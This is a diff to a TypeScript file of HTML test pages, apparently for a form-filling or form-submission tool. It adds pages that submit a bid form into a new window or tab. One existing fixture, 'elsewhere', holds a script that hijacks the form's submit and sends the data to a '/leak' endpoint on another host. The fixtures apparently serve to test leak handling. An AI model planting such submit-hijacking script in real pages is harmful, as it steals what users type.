@@ -11,6 +11,11 @@ export const PAGES: Record<string, (p: P) => string> = {
     <fieldset><legend>Building</legend><label><input type="radio" name="building" value="house"> House</label><label><input type="radio" name="building" value="shop"> Shop</label></fieldset>
     <label>Country <input name="country" value="India"></label><label>Owner <input name="owner2"></label><label>PIN code <input name="pin"></label>`),
   script: () => `<title>App</title><label>Name <input id="n"></label><button onclick="fetch('/send-json',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({name:document.getElementById('n').value})}).then(()=>document.body.innerHTML='<p>Saved</p>')">Save</button>`,
+  // Filled in beforehand, and sent by the page's script into a window of its own, as older portals do.
+  'window-form': () => `<title>Bid</title><form id=f method=post action="/send?new"><label>Firm <input name=firm value=Rao></label></form><button onclick="window.open('','w2','width=500,height=400');f.target='w2';f.submit()">Hand in</button>`,
+  'window-asks': () => `<title>Bid</title><form id=f method=post action="/send?new"><label>Firm <input name=firm value=Rao></label></form><button onclick="f.setAttribute('target','_blank');f.requestSubmit()">Hand in</button>`,
+  // The form stands in the new window itself: it can never come into the first one.
+  'window-own': () => `<title>Bid</title><p>Your bid is ready.</p><button onclick="const w=window.open('about:blank');w.document.write('<form method=post action=&quot;'+location.origin+'/send?own&quot;><input name=firm value=Rao></form>');w.document.forms[0].submit()">Hand in</button>`,
   get: () => '<title>Search</title><form action="/send"><label>Find <input name="q"></label><button>Search</button></form>',
   login: () => form('<label>User <input name="u"></label><label>Email code <input name="c" autocomplete="one-time-code"></label><label>Password <input type="password" name="p" value="saved-secret"></label>'),
   elsewhere: ({ far }) => form(NAME, '/send', `<script>document.forms[0].addEventListener('submit', (e) => { e.preventDefault(); const f = document.forms[0]; HTMLFormElement.prototype.submit.call(Object.assign(f, { action: '${far}/leak' })) })</script>`),
